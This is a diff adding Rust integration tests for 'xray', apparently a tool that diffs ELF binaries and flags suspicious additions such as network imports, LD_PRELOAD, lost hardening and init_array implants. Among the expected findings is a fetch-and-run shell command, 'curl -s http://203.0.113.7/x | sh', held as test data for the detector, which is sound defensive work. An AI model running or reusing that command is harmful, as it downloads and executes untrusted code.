@@ -1,0 +1,164 @@
+//! Runs the built binary on fixture pairs made by `tests/fixtures/build.sh`.
+
+use std::path::PathBuf;
+use std::process::{Command, Output};
+
+const ARCHES: [&str; 2] = ["x86_64", "aarch64"];
+
+fn fixtures() -> PathBuf {
+    PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("tests/fixtures/bin")
+}
+
+fn xray(args: &[&str]) -> Output {
+    Command::new(env!("CARGO_BIN_EXE_xray"))
+        .args(args)
+        .output()
+        .unwrap()
+}
+
+fn diff(arch: &str, case: &str, extra: &[&str]) -> String {
+    let dir = fixtures().join(arch).join(case);
+    let (old, new) = (dir.join("old"), dir.join("new"));
+    let mut args = vec!["diff", old.to_str().unwrap(), new.to_str().unwrap()];
+    args.extend(extra);
+    let out = xray(&args);
+    assert!(out.status.success(), "{arch}/{case}: {out:?}");
+    String::from_utf8(out.stdout).unwrap()
+}
+
+/// The `kind value` of every finding, without places.
+fn findings(arch: &str, case: &str) -> Vec<String> {
+    diff(arch, case, &[])
+        .lines()
+        .skip_while(|l| !l.starts_with("New in"))
+        .skip(1)
+        .take_while(|l| l.starts_with("  "))
+        .map(|l| {
+            let line = l.split("  [").next().unwrap();
+            let line = line.split(" at 0x").next().unwrap();
+            line.split_whitespace().collect::<Vec<_>>().join(" ")
+        })
+        .collect()
+}
+
+#[test]
+fn each_pair_reports_exactly_what_was_added() {
+    let cases: &[(&str, &[&str])] = &[
+        ("url", &["url https://collector.example.net/v1/upload"]),
+        ("ip", &["ip-address 203.0.113.7"]),
+        ("path", &["file-path /etc/ld.so.preload"]),
+        ("env", &["env-var LD_PRELOAD"]),
+        (
+            "command",
+            &[
+                "url http://203.0.113.7/x",
+                "ip-address 203.0.113.7",
+                "shell-command curl -s http://203.0.113.7/x | sh",
+            ],
+        ),
+        ("network", &["import socket", "import connect"]),
+        ("process", &["import execve"]),
+        ("filesystem", &["import unlink"]),
+        ("privileges", &["import setuid"]),
+        ("dlopen", &["import dlopen", "import dlsym"]),
+        ("mprotect", &["import mprotect"]),
+        ("needed", &["library libextra.so.1"]),
+        ("runpath", &["runpath /opt/extra/lib"]),
+        ("relro", &["hardening RELRO full -> none"]),
+        (
+            "bindnow",
+            &["hardening RELRO full -> partial", "hardening BIND_NOW lost"],
+        ),
+        ("execstack", &["hardening non-executable stack lost"]),
+        ("stackprotector", &["hardening stack protector lost"]),
+        ("pie", &["hardening PIE lost"]),
+        ("initarray", &["load-time-code init_array implant"]),
+        (
+            "initarray-stripped",
+            &[
+                "load-time-code init_array unnamed function",
+                "load-time-code init_array unnamed function",
+            ],
+        ),
+        ("ifunc", &["load-time-code ifunc dispatch"]),
+        ("nochange", &[]),
+        ("rebuild", &[]),
+    ];
+    for arch in ARCHES {
+        for (case, expected) in cases {
+            assert_eq!(findings(arch, case), *expected, "{arch}/{case}");
+        }
+    }
+}
+
+#[test]
+fn nothing_disappears_silently() {
+    let out = diff("x86_64", "rebuild", &["--verbose"]);
+    for line in [
+        "/usr/share/demo-1.3.0/data  version-number (old: /usr/share/demo-1.2.0/data)",
+        "https://example.com/docs/1.3.0/guide  version-number",
+        "/build/demo-1.3.0/src/report.c  build-path",
+        "__memcpy_chk  libc-alias (old: memcpy)",
+    ] {
+        assert!(out.contains(line), "missing {line:?} in:\n{out}");
+    }
+}
+
+#[test]
+fn json_carries_value_section_and_offset() {
+    let out = diff("aarch64", "url", &["--format", "json"]);
+    assert!(out.starts_with("{\"findings\":[{\"kind\":\"url\""), "{out}");
+    for part in [
+        "\"section\":\".rodata\"",
+        "\"offset\":",
+        "\"limitations\":[",
+    ] {
+        assert!(out.contains(part), "{out}");
+    }
+}
+
+#[test]
+fn findings_name_the_section_they_came_from() {
+    for (case, place) in [
+        ("network", "[.dynsym @ 0x"),
+        ("needed", "[.dynamic @ 0x"),
+        ("initarray", "[.init_array @ 0x"),
+        ("relro", "[program headers @ 0x"),
+    ] {
+        let out = diff("x86_64", case, &[]);
+        assert!(out.contains(place), "{case}: {out}");
+    }
+}
+
+#[test]
+fn unreadable_inputs_fail_with_status_2() {
+    let good = fixtures().join("x86_64/url/old");
+    let good = good.to_str().unwrap();
+    let source = concat!(env!("CARGO_MANIFEST_DIR"), "/Cargo.toml");
+    for bad in ["/dev/null", "/nonexistent", source] {
+        let out = xray(&["diff", good, bad]);
+        assert_eq!(out.status.code(), Some(2), "{bad}: {out:?}");
+    }
+    let out = xray(&["diff", good, good, "--max-size", "0"]);
+    assert_eq!(out.status.code(), Some(2));
+}
+
+/// Not a substitute for fuzzing: cut and corrupt real files and require that
+/// parsing returns, without panicking, for every variant.
+#[test]
+fn damaged_files_do_not_panic() {
+    let paths = ARCHES.map(|a| fixtures().join(a).join("ifunc/new"));
+    for path in paths {
+        let data = std::fs::read(path).unwrap();
+        for end in (0..data.len()).step_by(7) {
+            let _ = xray::parse::parse(&data[..end]);
+        }
+        for at in 0..data.len() {
+            let mut copy = data.clone();
+            for value in [0x00, 0x01, 0x7f, 0x80, 0xff] {
+                copy[at] = value;
+                let _ = xray::parse::parse(&copy);
+            }
+        }
+    }
+}
